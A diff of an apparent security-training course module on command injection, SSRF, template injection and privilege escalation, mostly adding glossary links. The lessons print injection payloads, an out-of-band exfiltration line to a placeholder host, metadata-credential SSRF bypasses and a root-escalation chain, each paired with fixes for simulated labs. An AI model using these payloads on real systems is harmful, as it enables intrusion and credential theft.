@@ -22,7 +22,7 @@ export const m04 = {
   title: 'From Web Bug to Shell: Injection and RCE',
   summary:
     'How a single backend bug becomes remote code execution, and what an attacker does next, for engineers who write the code these bugs live in.',
-  intro: `Module 3 got you a foothold through the browser. This module is about the most valuable foothold of all: making the **server itself** run commands you choose. That is Remote Code Execution (RCE), and it almost always starts with the same mistake: untrusted input reaching something that treats it as code: a shell, an HTTP client, a template engine, a config file.
+  intro: `Module 3 got you a [[foothold|foothold]] through the browser. This module is about the most valuable foothold of all: making the **server itself** run commands you choose. That is [[rce|Remote Code Execution]] (RCE), and it almost always starts with the same mistake: untrusted input reaching something that treats it as code: a shell, an [[http|HTTP]] client, a [[template-engine|template engine]], a config file.
 
 You write these systems, so you have an edge. You know that \`exec()\` spawns \`/bin/sh\`, that an HTTP client will happily fetch \`http://169.254.169.254\`, that a template string is just source code with holes in it. We will turn each of those into a flag, then write the fixed version in Node and Python.
 
@@ -38,7 +38,7 @@ Every lab runs against a **simulated** server and a **simulated** Linux box in y
       body: `
 ## The bug in one sentence
 
-**Command injection** happens when a program builds a shell command line out of untrusted input and hands it to a shell. The shell does what shells do (it interprets metacharacters), and your "argument" becomes extra commands.
+**[[command-injection|Command injection]]** happens when a program builds a shell command line out of untrusted input and hands it to a shell. The shell does what shells do (it interprets [[metacharacters|metacharacters]]), and your "argument" becomes extra commands.
 
 The classic shape, in Node:
 
@@ -56,7 +56,7 @@ The developer pictured \`ping -c 1 example.com\`. But \`exec\` runs its string t
 ping -c 1 example.com ; id
 \`\`\`
 
-and runs both, as whatever user the web server runs as (often \`www-data\`).
+and runs both, as whatever user the web server runs as (often [[www-data|\`www-data\`]]).
 
 ## The metacharacters that matter
 
@@ -68,7 +68,7 @@ A shell treats these as control, not data. Any one of them ends your "argument" 
 | \`|\` | pipe output into the next command | \`x | id\` |
 | \`&&\` | run next **if the first succeeds** | \`x && id\` |
 | \`||\` | run next **if the first fails** | \`nonexistent || id\` |
-| \`$(cmd)\` | command substitution: run \`cmd\`, paste its output | \`x$(id)\` |
+| \`$(cmd)\` | [[command-substitution\\|command substitution]]: run \`cmd\`, paste its output | \`x$(id)\` |
 | \`\\\`cmd\\\`\` | older command substitution (backticks) | \`x\\\`id\\\`\` |
 | \`&\` | run in the background | \`x & id\` |
 | newline | a line break is a command separator too | |
@@ -116,15 +116,15 @@ import subprocess
 subprocess.run(["ping", "-c", "1", host], shell=False, timeout=5)
 \`\`\`
 
-On top of "no shell", **validate the input** for what it is supposed to be. A hostname or IP matches a tight allowlist; reject everything else:
+On top of "no shell", **validate the input** for what it is supposed to be. A hostname or IP matches a tight [[allowlist|allowlist]]; reject everything else:
 
 \`\`\`js
 if (!/^[a-zA-Z0-9.-]{1,253}$/.test(host)) return res.status(400).send('bad host')
 \`\`\`
 
-Defence in depth: run the service as an unprivileged user, drop it in a container with a read-only filesystem, and never let it reach the secrets it does not need. You cannot always prevent the bug, but you can make the shell it gives up worthless.
+[[defense-in-depth|Defence in depth]]: run the service as an unprivileged user, drop it in a [[container|container]] with a read-only filesystem, and never let it reach the secrets it does not need. You cannot always prevent the bug, but you can make the shell it gives up worthless.
 
-> **Rule of thumb:** if you are building a command as a *string*, you are one metacharacter away from RCE. Build it as an *argument vector* instead.
+> **Rule of thumb:** if you are building a command as a *string*, you are one metacharacter away from [[rce|RCE]]. Build it as an *[[argv|argument vector]]* instead.
 `,
       challenge: {
         type: 'browser',
@@ -200,30 +200,30 @@ You get the ping replies **and** \`uid=1000(www-data) ...\`. Two commands ran.
       body: `
 ## When you cannot see the output
 
-Real targets rarely echo the command output back. The endpoint queues a job, sends an email, writes a log, and tells you nothing. This is **blind** command injection. You still have execution; you just need another channel to learn the result.
+Real targets rarely echo the command output back. The endpoint queues a job, sends an email, writes a log, and tells you nothing. This is **[[blind-injection|blind]]** [[command-injection|command injection]]. You still have execution; you just need another channel to learn the result.
 
 Three standard channels:
 
-1. **Time-based**: make the server pause and measure the response. \`x; sleep 5\` taking 5 seconds longer confirms execution without any output. You can even exfiltrate one bit at a time: \`$(test <condition> && sleep 5)\`.
-2. **Out-of-band (OOB)**: make the server reach *you*: \`x; curl http://YOUR-HOST/$(whoami)\` or a DNS lookup of \`$(whoami).yourdomain\`. The request arriving at your server carries the data. This is how you confirm injection on a box that returns nothing (e.g. the classic Log4Shell probe).
-3. **Second-order / write-to-web-root**: if the box runs a web server, write the command output into a file the web server serves, then fetch it over HTTP. That is this lab.
+1. **[[time-based|Time-based]]**: make the server pause and measure the response. \`x; sleep 5\` taking 5 seconds longer confirms execution without any output. You can even [[exfiltration|exfiltrate]] one bit at a time: \`$(test <condition> && sleep 5)\`.
+2. **[[oob|Out-of-band]] (OOB)**: make the server reach *you*: \`x; curl http://YOUR-HOST/$(whoami)\` or a [[dns|DNS]] lookup of \`$(whoami).yourdomain\`. The request arriving at your server carries the data. This is how you confirm injection on a box that returns nothing (e.g. the classic [[log4shell|Log4Shell]] probe).
+3. **[[second-order|Second-order]] / write-to-web-root**: if the box runs a web server, write the command output into a file the web server serves, then fetch it over [[http|HTTP]]. That is this lab.
 
 ## Filters, and why they lose
 
-Teams often "fix" injection by blocking characters instead of removing the shell. That is a denylist, and denylists leak. If they block \`;\` you still have \`|\`, \`&&\`, \`||\`, newlines and \`$()\`. If they block **spaces**, the shell offers several ways to make whitespace without typing a space:
+Teams often "fix" injection by blocking characters instead of removing the shell. That is a [[denylist|denylist]], and denylists leak. If they block \`;\` you still have \`|\`, \`&&\`, \`||\`, newlines and \`$()\`. If they block **spaces**, the shell offers several ways to make whitespace without typing a space:
 
 | Technique | Looks like | Note |
 |---|---|---|
-| \`$IFS\` / \`\${IFS}\` | \`cat\${IFS}/etc/passwd\` | the Internal Field Separator expands to whitespace on a real shell |
-| Tab instead of space | URL-encode a real tab as \`%09\` | the shell splits on tabs too |
-| Brace expansion | \`{cat,/etc/passwd}\` | the comma becomes an argument boundary |
-| Redirection | \`cat</etc/passwd\` | \`<\` needs no space around it |
+| [[ifs\\|\`$IFS\`]] / \`\${IFS}\` | \`cat\${IFS}/etc/passwd\` | the Internal Field Separator expands to whitespace on a real shell |
+| Tab instead of space | [[url-encoding\\|URL-encode]] a real tab as \`%09\` | the shell splits on tabs too |
+| [[brace-expansion\\|Brace expansion]] | \`{cat,/etc/passwd}\` | the comma becomes an argument boundary |
+| [[redirection\\|Redirection]] | \`cat</etc/passwd\` | \`<\` needs no space around it |
 
 **In this lab's shell, use redirection.** \`<\` feeds a file to a command's standard input and \`>\` sends output to a file, and neither needs a surrounding space. That lets you build a whole command with no space characters at all.
 
 ## The plan for this lab
 
-The page blocks \`;\`, \`&\` and whitespace, and shows you nothing. But the server also serves static files from its web root, \`/var/www/html\`. So:
+The page blocks \`;\`, \`&\` and whitespace, and shows you nothing. But the server also serves static files from its [[web-root|web root]], \`/var/www/html\`. So:
 
 1. Use \`|\` to chain a second command (no \`;\` needed).
 2. Read the flag file and redirect it into the web root, with no spaces:
@@ -234,8 +234,8 @@ The page blocks \`;\`, \`&\` and whitespace, and shows you nothing. But the serv
 
 The fix is identical to lesson 1 (**do not call a shell, validate the input**) because blind and visible injection are the *same bug* seen through different windows. A denylist of characters is not a fix; it is a speed bump. Two extra habits help you catch what you miss:
 
-- **Egress filtering.** A diagnostics box has no business making outbound DNS or HTTP to the internet. Block it, and OOB exfiltration dies.
-- **Logging and alerting on the tool's own behaviour.** A \`ping\` helper that suddenly spawns \`curl\`, \`cat\` or \`/bin/sh\` is an incident. Seccomp/AppArmor profiles can forbid those \`execve\`s outright.
+- **[[egress-filtering|Egress filtering]].** A diagnostics box has no business making outbound DNS or HTTP to the internet. Block it, and OOB exfiltration dies.
+- **Logging and alerting on the tool's own behaviour.** A \`ping\` helper that suddenly spawns [[curl|\`curl\`]], \`cat\` or \`/bin/sh\` is an incident. [[seccomp|Seccomp]]/AppArmor profiles can forbid those \`execve\`s outright.
 
 **Fixed (Node), same as before. The shape never changes:**
 \`\`\`js
@@ -340,20 +340,20 @@ Before you reach for a clever injection, check whether the keys to the kingdom a
 
 | What leaks | Where to look | Why it is there |
 |---|---|---|
-| App config & DB/API creds | \`/.env\`, \`/config.php.bak\`, \`/application.yml\` | copied into the web root, served as a static file |
+| App config & DB/API creds | [[dotenv\\|\`/.env\`]], \`/config.php.bak\`, \`/application.yml\` | copied into the [[web-root\\|web root]], served as a static file |
 | Source + history | \`/.git/\` (try \`/.git/config\`, \`/.git/HEAD\`) | \`git clone\`/\`git pull\` on the server left the repo under the docroot |
 | Secrets & internals | \`/actuator/env\`, \`/debug\`, \`/phpinfo.php\` | debug features left on in production |
-| Everything | a verbose **stack trace** on an error | framework in debug mode prints config, paths, sometimes secrets |
+| Everything | a verbose **[[stack-trace\\|stack trace]]** on an error | framework in debug mode prints config, paths, sometimes secrets |
 
-An \`.env\` served over HTTP is a 20-second game over: it usually holds the database password, a JWT signing secret, cloud keys and third-party API tokens.
+An \`.env\` served over [[http|HTTP]] is a 20-second game over: it usually holds the database password, a [[jwt|JWT]] [[signing-secret|signing secret]], cloud keys and third-party API tokens.
 
 ## Turning a leaked token into access
 
 A secret is only interesting when you *use* it. The pattern:
 
 1. **Discover** the leak (\`GET /.env\`).
-2. **Read** a credential: a DB password, an API key, an admin token.
-3. **Replay** it where it grants power: the database, the cloud API, or an internal admin endpoint that trusts a \`Authorization: Bearer <token>\` header.
+2. **Read** a credential: a DB password, an [[api-key|API key]], an admin token.
+3. **Replay** it where it grants power: the database, the cloud API, or an internal admin endpoint that trusts a [[bearer-token|\`Authorization: Bearer <token>\`]] header.
 
 That is the whole chain in this lab: the \`.env\` leaks \`ADMIN_API_TOKEN\`, and the admin API hands over the flag to anyone who presents it.
 
@@ -361,14 +361,14 @@ That is the whole chain in this lab: the \`.env\` leaks \`ADMIN_API_TOKEN\`, and
 
 **Do not ship the secret.**
 - Keep \`.env\`, \`.git\`, backups and dumps **out of the document root**. Your web server should 404 them. For nginx: \`location ~ /\\. { deny all; }\`.
-- Inject secrets at runtime from a secret manager (Vault, AWS/GCP Secrets Manager, k8s secrets) or environment variables set by the orchestrator, not a file that can be copied by accident.
-- Build artifacts should be minimal: a multi-stage Docker build that copies only the compiled app, never the repo and its \`.git\`.
+- Inject secrets at runtime from a [[secret-manager|secret manager]] (Vault, AWS/GCP Secrets Manager, k8s secrets) or [[environment-variable|environment variables]] set by the orchestrator, not a file that can be copied by accident.
+- Build artifacts should be minimal: a [[multi-stage-build|multi-stage Docker build]] that copies only the compiled app, never the repo and its \`.git\`.
 
-**Turn debug off in production.** \`APP_DEBUG=false\`, \`FLASK_DEBUG=0\`, \`NODE_ENV=production\`. Lock down Spring Boot Actuator (\`management.endpoints.web.exposure.include\` should not be \`*\`). Return a generic 500 page; log the stack trace server-side only.
+**Turn debug off in production.** \`APP_DEBUG=false\`, \`FLASK_DEBUG=0\`, \`NODE_ENV=production\`. Lock down Spring Boot [[actuator|Actuator]] (\`management.endpoints.web.exposure.include\` should not be \`*\`). Return a generic 500 page; log the stack trace server-side only.
 
-**Scan for leaks continuously.** Pre-commit hooks and CI secret scanners (gitleaks, trufflehog, GitHub secret scanning) catch keys *before* they ship. And when a secret does leak, the only safe response is to **rotate it**. Assume it is burned.
+**Scan for leaks continuously.** [[pre-commit-hook|Pre-commit hooks]] and CI [[secret-scanning|secret scanners]] (gitleaks, trufflehog, GitHub secret scanning) catch keys *before* they ship. And when a secret does leak, the only safe response is to **rotate it**. Assume it is burned.
 
-**Least privilege for every credential.** The token in this lab can read everything. A token scoped to exactly one read-only operation would have leaked far less. Short TTLs and per-service identities limit the blast radius when (not if) one gets out.
+**[[least-privilege|Least privilege]] for every credential.** The token in this lab can read everything. A token scoped to exactly one read-only operation would have leaked far less. Short [[ttl|TTLs]] and per-service identities limit the [[blast-radius|blast radius]] when (not if) one gets out.
 
 \`\`\`js
 // Vulnerable: debug handler that dumps the environment in production
@@ -459,7 +459,7 @@ Authorization: Bearer adm_live_3b9c2f7a1e8d4
       body: `
 ## The server is a browser you control
 
-Lots of features fetch a URL on the server's behalf: "import from URL", "add a link preview", webhooks, PDF/screenshot generators, avatar-by-URL. If the server fetches a URL **you supply**, you have **SSRF**: you can point it at things *the server* can reach but *you* cannot.
+Lots of features fetch a URL on the server's behalf: "import from URL", "add a link preview", [[webhook|webhooks]], PDF/screenshot generators, avatar-by-URL. If the server fetches a URL **you supply**, you have **[[ssrf|SSRF]]**: you can point it at things *the server* can reach but *you* cannot.
 
 \`\`\`js
 app.post('/preview', async (req, res) => {
@@ -471,11 +471,11 @@ app.post('/preview', async (req, res) => {
 From the public internet you can only talk to the front door. The server, however, sits inside the network and can reach:
 
 - **Internal services**: admin panels, databases, dashboards bound to private IPs or \`localhost\`, built with "no one outside can reach this" as their only defence.
-- **The cloud metadata service** at \`http://169.254.169.254/\`. On a cloud VM this returns instance config and, crucially, **temporary IAM credentials** for the role attached to the machine. SSRF to metadata is how several very large breaches started.
+- **The [[metadata-service|cloud metadata service]]** at \`http://169.254.169.254/\`. On a cloud VM this returns instance config and, crucially, **temporary [[iam|IAM credentials]]** for the role attached to the machine. SSRF to metadata is how several very large breaches started.
 
 ## Reaching the metadata service
 
-On AWS IMDSv1 the credentials are a plain GET away:
+On AWS [[imds|IMDSv1]] the credentials are a plain GET away:
 
 \`\`\`
 http://169.254.169.254/latest/meta-data/iam/security-credentials/
@@ -488,23 +488,23 @@ Those keys let you act as the server's role against the cloud API.
 
 ## Beating a naive blocklist
 
-The common "fix" is to blocklist the scary strings: \`169.254.169.254\` and \`localhost\`. Blocklists of hostnames are easy to walk around, because **many names point at the same place**:
+The common "fix" is to [[denylist|blocklist]] the scary strings: \`169.254.169.254\` and \`localhost\`. Blocklists of hostnames are easy to walk around, because **many names point at the same place**:
 
 - \`localhost\` is blocked, but \`127.0.0.1\`, \`127.1\`, \`0.0.0.0\`, \`[::1]\`, or \`2130706433\` (decimal) are not.
-- The metadata IP is blocked, but a DNS name that resolves to it is not. Cloaking services and plain internal DNS entries (\`metadata.internal\`) sail straight through.
+- The metadata IP is blocked, but a [[dns|DNS]] name that resolves to it is not. Cloaking services and plain internal DNS entries (\`metadata.internal\`) sail straight through.
 - Decimal/octal/hex IP encodings, redirects (the blocklist checks your URL, then the server follows a 302 to \`169.254.169.254\`), and IPv6 forms all bypass string matching.
 
-In this lab the blocklist rejects the literal \`169.254.169.254\` and \`localhost\`. You will reach the metadata service through its DNS name \`metadata.internal\`, and the localhost-only admin service through \`127.0.0.1\`.
+In this lab the blocklist rejects the literal \`169.254.169.254\` and \`localhost\`. You will reach the metadata service through its DNS name \`metadata.internal\`, and the [[loopback|localhost]]-only admin service through \`127.0.0.1\`.
 
 ## The subtle fix: allowlist and resolve-then-check
 
 You cannot denylist your way out of SSRF. What works:
 
-1. **Allowlist** the destinations the feature legitimately needs (specific hosts/domains, https only). Reject everything else. If it only ever fetches \`https://*.trusted-cdn.com\`, enforce exactly that.
-2. **Resolve the hostname yourself, then validate the resulting IP** against a denylist of private ranges (RFC 1918, loopback, link-local \`169.254.0.0/16\`), and **connect to that same IP**. Beware **DNS rebinding**: if you resolve for the check and then let the HTTP client resolve again, an attacker's DNS can return a public IP the first time and \`169.254.169.254\` the second. Pin the checked IP.
+1. **[[allowlist|Allowlist]]** the destinations the feature legitimately needs (specific hosts/domains, https only). Reject everything else. If it only ever fetches \`https://*.trusted-cdn.com\`, enforce exactly that.
+2. **Resolve the hostname yourself, then validate the resulting IP** against a denylist of private ranges ([[rfc1918|RFC 1918]], loopback, [[link-local|link-local]] \`169.254.0.0/16\`), and **connect to that same IP**. Beware **[[dns-rebinding|DNS rebinding]]**: if you resolve for the check and then let the [[http|HTTP]] client resolve again, an attacker's DNS can return a public IP the first time and \`169.254.169.254\` the second. Pin the checked IP.
 3. **Disable redirects**, or re-run the IP check on every hop.
-4. **Require IMDSv2.** It needs a \`PUT\` to fetch a session token first and sets a hop limit, so a simple GET-based SSRF cannot read credentials. Set \`HttpTokens=required\` on your instances.
-5. **Network egress policy.** The app server should not be able to open arbitrary outbound connections at all.
+4. **Require IMDSv2.** It needs a \`PUT\` to fetch a [[session|session token]] first and sets a hop limit, so a simple GET-based SSRF cannot read credentials. Set \`HttpTokens=required\` on your instances.
+5. **Network [[egress-filtering|egress policy]].** The app server should not be able to open arbitrary outbound connections at all.
 
 **Fixed (Node), allowlist + pinned IP (sketch):**
 \`\`\`js
@@ -632,7 +632,7 @@ The blocklist only matches the literal strings \`169.254.169.254\` and \`localho
       body: `
 ## Data vs. template
 
-A template engine turns a template plus data into a string: \`Hello {{ name }}\` + \`{name: "Sam"}\` → \`Hello Sam\`. The holes (\`{{ ... }}\`) are tiny programs in the engine's language. That is fine, **as long as the template is written by you and only the data comes from the user.**
+A [[template-engine|template engine]] turns a template plus data into a string: \`Hello {{ name }}\` + \`{name: "Sam"}\` → \`Hello Sam\`. The holes (\`{{ ... }}\`) are tiny programs in the engine's language. That is fine, **as long as the template is written by you and only the data comes from the user.**
 
 The bug is mixing the two: building the *template* out of user input.
 
@@ -656,11 +656,11 @@ The universal probe is a math expression, because it is harmless and unambiguous
 #{7*7}         → 49    Thymeleaf-style
 \`\`\`
 
-If \`{{7*7}}\` comes back as \`49\`, you have SSTI. If it comes back literally as \`{{7*7}}\`, you do not. Which engine it is tells you how to escalate, since each has its own route from expression to RCE:
+If \`{{7*7}}\` comes back as \`49\`, you have [[ssti|SSTI]]. If it comes back literally as \`{{7*7}}\`, you do not. Which engine it is tells you how to escalate, since each has its own route from expression to [[rce|RCE]]:
 
 | Engine | Language | Typical RCE route |
 |---|---|---|
-| Jinja2 (Python/Flask) | Python expressions | walk \`"".__class__.__mro__\` to \`subprocess\` |
+| [[jinja2\\|Jinja2]] (Python/Flask) | Python expressions | walk \`"".__class__.__mro__\` to \`subprocess\` |
 | Twig (PHP) | Twig | \`{{ ['id']|filter('system') }}\` |
 | Freemarker (Java) | FTL | \`<#assign ex="freemarker.template.utility.Execute"?new()>\` |
 | Handlebars / Nunjucks (JS) | JS | reach \`constructor.constructor('return process')()\` |
@@ -691,7 +691,7 @@ return render_template("hi.html", name=request.args["name"])   # name is data
 return render_template_string("Hello " + request.args["name"]) # name is template
 \`\`\`
 
-If you genuinely must let users supply templates (a newsletter builder, say), run them in a **sandboxed engine** designed for untrusted input (e.g. a logic-less engine, or Jinja2's \`SandboxedEnvironment\`), and assume sandbox escapes exist, so isolate the process too. Auto-escaping protects against XSS in the *output*; it does nothing for SSTI, which is about the *input* being parsed as code.
+If you genuinely must let users supply templates (a newsletter builder, say), run them in a **[[sandbox|sandboxed]] engine** designed for untrusted input (e.g. a logic-less engine, or Jinja2's \`SandboxedEnvironment\`), and assume sandbox escapes exist, so isolate the process too. [[auto-escaping|Auto-escaping]] protects against [[xss|XSS]] in the *output*; it does nothing for SSTI, which is about the *input* being parsed as code.
 `,
       challenge: {
         type: 'browser',
@@ -795,29 +795,29 @@ If you genuinely must let users supply templates (a newsletter builder, say), ru
       body: `
 ## A shell as \`www-data\` is the beginning
 
-RCE through the web usually lands you as a **low-privilege service account**: \`www-data\`, \`app\`, \`nginx\`. That account can read the web app and little else. Real impact comes from **chaining**: foothold → loot → lateral move → privilege escalation → root. This lab walks the full chain end to end, and reuses the Linux skills from Module 1.
+[[rce|RCE]] through the web usually lands you as a **low-privilege [[service-account|service account]]**: [[www-data|\`www-data\`]], \`app\`, \`nginx\`. That account can read the web app and little else. Real impact comes from **chaining**: [[foothold|foothold]] → loot → lateral move → privilege escalation → root. This lab walks the full chain end to end, and reuses the Linux skills from Module 1.
 
 ## Step 1: loot the foothold
 
-The first thing a web shell can always read is the application itself, and apps keep their database and service credentials in config:
+The first thing a [[web-shell|web shell]] can always read is the application itself, and apps keep their database and service credentials in config:
 
 \`\`\`
 /var/www/app/.env           DB_PASSWORD=...
 config.php, settings.py, application.yml, docker-compose.yml
 \`\`\`
 
-So you injure the box with a command injection (lesson 1) and read its config.
+So you injure the box with a [[command-injection|command injection]] (lesson 1) and read its config.
 
 ## Step 2: credential reuse, the attacker's best friend
 
-People reuse passwords, and so do deployments. A database password is very often **also** a Linux user's password, an SSH password, or the admin panel password. Every secret you find, you try everywhere:
+People reuse passwords, and so do deployments. A database password is very often **also** a Linux user's password, an [[ssh|SSH]] password, or the admin panel password. Every secret you find, you try everywhere:
 
 \`\`\`
 su <user>            # does the DB password work for a shell user?
 ssh <user>@host      # does it work over SSH?
 \`\`\`
 
-In this lab the DB password in \`.env\` is also the SSH password of the \`deploy\` user. That turns a blind-ish web foothold into a real interactive shell as a human user.
+In this lab the DB password in [[dotenv|\`.env\`]] is also the SSH password of the \`deploy\` user. That turns a [[blind-injection|blind]]-ish web foothold into a real interactive shell as a human user.
 
 ## Step 3: local privilege escalation
 
@@ -829,7 +829,7 @@ sudo -l                          # what may I run as root, perhaps NOPASSWD?
 find / -perm -4000 2>/dev/null   # which SUID binaries exist?
 \`\`\`
 
-A single over-broad \`sudo\` rule is all it takes. Here \`deploy\` may run \`/usr/bin/less\` as root with no password, and \`less\` can read any file as root (and spawn a shell). Straight to \`/root/flag.txt\`.
+A single over-broad \`sudo\` rule is all it takes. Here \`deploy\` may run \`/usr/bin/less\` as [[root|root]] with no password, and \`less\` can read any file as root (and spawn a shell). Straight to \`/root/flag.txt\`.
 
 ## Doing it in this lab
 
@@ -840,7 +840,7 @@ You have two panes: a **Browser** (the vulnerable web app on the target) and a *
    curl 'http://10.10.0.9/?host=127.0.0.1;cat /var/www/app/.env'
    \`\`\`
    Note the \`DB_PASSWORD\`.
-2. **Credential reuse → SSH in.**
+2. **[[credential-reuse|Credential reuse]] → SSH in.**
    \`\`\`
    ssh deploy@10.10.0.9
    \`\`\`
@@ -855,11 +855,11 @@ You have two panes: a **Browser** (the vulnerable web app on the target) and a *
 
 No single control stops every step, which is the point. Layer them:
 
-- **Kill step 1 at the source:** the injection fix from lesson 1 (no shell + input allowlist). No RCE, no chain.
-- **Break credential reuse:** unique, randomly-generated secrets per service, stored in a secret manager. The DB password should never equal a login password. Service accounts (\`www-data\`, \`deploy\`) should have **no interactive login and no password**: SSH keys only, or no SSH at all.
-- **Least privilege locally:** the web user owns nothing it does not serve, and config files holding secrets are \`600\` owned by a *different* user, so a web RCE cannot read them.
-- **Tighten sudo and SUID:** grant sudo for specific scripts with fixed arguments, never general tools like \`less\`, \`find\`, \`vim\`, \`awk\` (see GTFOBins). Audit SUID binaries.
-- **Detect the lateral move:** an SSH login *from* a web server to an app user is deeply abnormal. Alert on it. Segment the network so a web box cannot SSH to its neighbours.
+- **Kill step 1 at the source:** the injection fix from lesson 1 (no shell + input [[allowlist|allowlist]]). No RCE, no chain.
+- **Break credential reuse:** unique, randomly-generated secrets per service, stored in a [[secret-manager|secret manager]]. The DB password should never equal a login password. Service accounts (\`www-data\`, \`deploy\`) should have **no interactive login and no password**: [[ssh-key|SSH keys]] only, or no SSH at all.
+- **[[least-privilege|Least privilege]] locally:** the web user owns nothing it does not serve, and config files holding secrets are \`600\` owned by a *different* user, so a web RCE cannot read them.
+- **Tighten [[sudo|sudo]] and [[suid|SUID]]:** grant sudo for specific scripts with fixed arguments, never general tools like \`less\`, \`find\`, \`vim\`, \`awk\` (see [[gtfobins|GTFOBins]]). Audit SUID binaries.
+- **Detect the [[lateral-movement|lateral move]]:** an SSH login *from* a web server to an app user is deeply abnormal. Alert on it. [[segmentation|Segment]] the network so a web box cannot SSH to its neighbours.
 
 The attacker only needs the chain to hold once. You need every link to resist, so assume each layer will fail and make the next one catch it.
 `,
